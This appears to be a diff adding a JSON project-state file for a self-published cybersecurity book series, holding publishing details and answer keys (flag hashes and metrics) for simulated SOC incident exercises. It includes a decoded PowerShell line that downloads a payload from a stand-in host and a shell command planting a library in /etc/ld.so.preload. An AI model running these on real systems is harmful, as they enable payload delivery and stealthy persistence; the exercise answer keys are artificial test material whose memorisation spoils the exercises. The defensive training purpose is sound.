@@ -1,0 +1,220 @@
+{
+  "preferences": {
+    "chat_language": [
+      "Roman Urdu",
+      "Urdu",
+      "English"
+    ],
+    "forbidden_chat_language": [
+      "Hindi (Devanagari)"
+    ],
+    "book_language": "International English (Clean US English)",
+    "privacy_rule": "Never include file sizes, internal bug counts, or personal/private notes in public deliverables."
+  },
+  "series_status": {
+    "series_name": "The Practical Cybersecurity Playbook Series",
+    "book_1": {
+      "title": "The Practical Cybersecurity & CTF Playbook",
+      "status": "Live (Kindle $5.99 + PB $16.99)"
+    },
+    "book_2": {
+      "title": "The Practical Python for Cybersecurity Playbook",
+      "status": "Kindle Live ($8.49) + PB Publishing ($17.99)"
+    },
+    "book_3": {
+      "title": "The Practical SOC Analyst & Incident Response Playbook",
+      "subtitle": "Hands-On Alert Triage, SIEM Queries, Endpoint & Cloud Forensics, Ransomware Containment, Threat Hunting, and Interview Drills",
+      "blueprint_version": "v3.0 (Principal-Researcher Edition)",
+      "target_pages": 160,
+      "trim": "6x9 Standard Color White, No Bleed, Matte",
+      "inside_gutter_in": 0.625,
+      "spine_in": 0.3603,
+      "cover_wrap_in": "12.6103 x 9.2500 (zero manual white barcode box)",
+      "pricing_usd": {
+        "paperback": 19.99,
+        "ebook": 8.99
+      },
+      "code_width_max_chars": 62,
+      "standalone": true,
+      "phase_1_status": "COMPLETE & 14/14 UNIT TESTS PASSING"
+    },
+    "deferred_until_book3_done": [
+      "KDP Series Page",
+      "Book 1 Free/Paid Promotion",
+      "Author Central URL/Book 2 Claim (tomorrow)"
+    ]
+  },
+  "companion_tools": {
+    "promptshield": {
+      "version": "v1.1.1",
+      "status": "Final & Locked",
+      "live_pwa": "https://ahmadch-sec.github.io/promptshield/",
+      "repo": "https://github.com/ahmadch-sec/promptshield"
+    },
+    "cyberops_bench": {
+      "repo": "https://github.com/ahmadch-sec/cyberops-bench",
+      "live_pwa": "https://ahmadch-sec.github.io/cyberops-bench/"
+    }
+  },
+  "book3_verified_metrics": {
+    "TICKET-301": {
+      "alerts": 4,
+      "escalated_alert": "ALT-301-04"
+    },
+    "TICKET-302": {
+      "total_events": 62,
+      "anomalous_chain": 2,
+      "decoded_ps": "Write-Host 'SIMULATED_STAGE2'; iwr https://cdn-sync.example/cfg -OutFile $env:TEMP\\c.dat"
+    },
+    "TICKET-303": {
+      "authorized_probes": 48,
+      "post_window_unauthorized": 6,
+      "fw_denies": 18
+    },
+    "TICKET-304": {
+      "total_events": 14,
+      "spray_failures": 9,
+      "kerberoast_target": "svc-sql-report"
+    },
+    "TICKET-305": {
+      "total_events": 9,
+      "granted_access": "0x1010",
+      "unresolved_frame": "UNKNOWN(00007FF7A1B20410)"
+    },
+    "TICKET-306": {
+      "audit_records": 17,
+      "audit_events": 5,
+      "hex_preload": "2F62696E2F7368002D63006563686F202F6465762F73686D2F2E6C69626E65746D6F6E2E736F203E202F6574632F6C642E736F2E7072656C6F6164",
+      "decoded_preload": "/bin/sh -c echo /dev/shm/.libnetmon.so > /etc/ld.so.preload",
+      "memfd_pid": 4912
+    },
+    "TICKET-307": {
+      "signins": 4,
+      "audit_events": 2,
+      "replayed_session": "sid-9941-et"
+    },
+    "TICKET-308": {
+      "beacon_count": 24,
+      "beacon_mean_s": 59.68,
+      "beacon_stdev_s": 3.52,
+      "beacon_cv": 0.0589,
+      "benign_cv": 1.4111,
+      "min_dns_exfil_entropy": 3.919
+    },
+    "TICKET-309": {
+      "events": 11,
+      "files_encrypted": 0,
+      "containment_utc": "2027-01-17T06:54:12Z"
+    },
+    "TICKET-310": {
+      "raw_sha256": "29f43f9b23c35094fef10c0d8868c4d482585dc845a7a8be4e8c1cf9a2d17e5e",
+      "hidden_tag_chars": 47,
+      "synced_with_promptshield": "v1.1.1"
+    },
+    "SHIFT-311": {
+      "alerts": 6,
+      "true_positives": 3,
+      "false_positives": 3
+    }
+  },
+  "book3_tab08_flag_hashes": [
+    {
+      "id": "TICKET-301",
+      "book": "Book 3",
+      "chapter": "Ch. 1",
+      "title": "SOC Queue Triage & SLA Escalation",
+      "verdict": "Escalate ALT-301-04 (P2) / Close 3 Benign",
+      "sha256": "faba5355e0193aaf5fa2e4e8a67b8d649568ece284ff2efde3bcb9b50b6b2519"
+    },
+    {
+      "id": "TICKET-302",
+      "book": "Book 3",
+      "chapter": "Ch. 2",
+      "title": "Multi-SIEM Rare Parent-Child Hunt",
+      "verdict": "True Positive (Medium)",
+      "sha256": "d902b694570f7b226e0516f7d4a8b410b4b0555c5e8a0ad1186d91fc4bb7d042"
+    },
+    {
+      "id": "TICKET-303",
+      "book": "Book 3",
+      "chapter": "Ch. 3",
+      "title": "Authorized Scanner False-Positive Tuning",
+      "verdict": "Benign False Positive (CHG-2027-0113)",
+      "sha256": "9c1c17daa95e16019d50c867e16cc75a761d768db1b33fb2e6585891e0e67a3b"
+    },
+    {
+      "id": "TICKET-304",
+      "book": "Book 3",
+      "chapter": "Ch. 4",
+      "title": "AD Kerberoasting & NTSTATUS Password Spray",
+      "verdict": "True Positive (High)",
+      "sha256": "2a444ac12787f0eb7c0d8be011537576319c09fc49bdbc54a821d1331767a322"
+    },
+    {
+      "id": "TICKET-305",
+      "book": "Book 3",
+      "chapter": "Ch. 5",
+      "title": "Sysmon LSASS 0x1010 CallTrace & Run-Key",
+      "verdict": "True Positive (Critical)",
+      "sha256": "d68c2fe63723dbeeefb896ae4c4433a9867352b9605fd81d623b35b417e4ea86"
+    },
+    {
+      "id": "TICKET-306",
+      "book": "Book 3",
+      "chapter": "Ch. 6",
+      "title": "Linux auditd ld.so.preload & Fileless memfd",
+      "verdict": "True Positive (High)",
+      "sha256": "768bad62c8bc63fce13f040fd4821d84e05c1871360fed171507fff6af4dccd5"
+    },
+    {
+      "id": "TICKET-307",
+      "book": "Book 3",
+      "chapter": "Ch. 7",
+      "title": "Cloud AiTM Session Replay & OAuth BEC",
+      "verdict": "True Positive (Critical)",
+      "sha256": "84c5aff8aa2224730d1c7c0e23cdbde5675329548fa87374659f2546c6795c8b"
+    },
+    {
+      "id": "TICKET-308",
+      "book": "Book 3",
+      "chapter": "Ch. 8",
+      "title": "Zeek C2 Jitter CV, JA4 TLS & DNS Tunnel",
+      "verdict": "True Positive (High)",
+      "sha256": "d9c25f50a6f55c5bb53b679537e61b18e29b21ba4c11bd692fffeab8718a0c51"
+    },
+    {
+      "id": "TICKET-309",
+      "book": "Book 3",
+      "chapter": "Ch. 9",
+      "title": "Ransomware Precursor & Live PICERL Containment",
+      "verdict": "True Positive (Critical)",
+      "sha256": "8a867f66ca695fca47e9033cd6bee1d6f3f3c31e50153bbe5ce7becaa7dcfd15"
+    },
+    {
+      "id": "TICKET-310",
+      "book": "Book 3",
+      "chapter": "Ch. 10",
+      "title": "AI SOC Stealth Unicode Tag Block & PromptShield",
+      "verdict": "True Positive (Medium)",
+      "sha256": "2257f64a507230291a80abcb2afe38798219482deff890c206394d26cb2e4bca"
+    },
+    {
+      "id": "SHIFT-311",
+      "book": "Book 3",
+      "chapter": "Ch. 11",
+      "title": "4-Hour Mixed Shift Capstone (INC-2027-0118-MRD)",
+      "verdict": "Mixed Capstone (3 True Positives + 3 Red Herrings)",
+      "sha256": "c364544ad3800c4b52a972e876791b0572e92e1a10dd38e506668d69c1483863"
+    }
+  ],
+  "book3_verified_epochs": {
+    "TICKET-306_auditd_start": {
+      "epoch": 1800011105,
+      "utc": "2027-01-15T11:05:05Z"
+    },
+    "TICKET-308_zeek_start": {
+      "epoch": 1800122400,
+      "utc": "2027-01-16T18:00:00Z"
+    }
+  }
+}
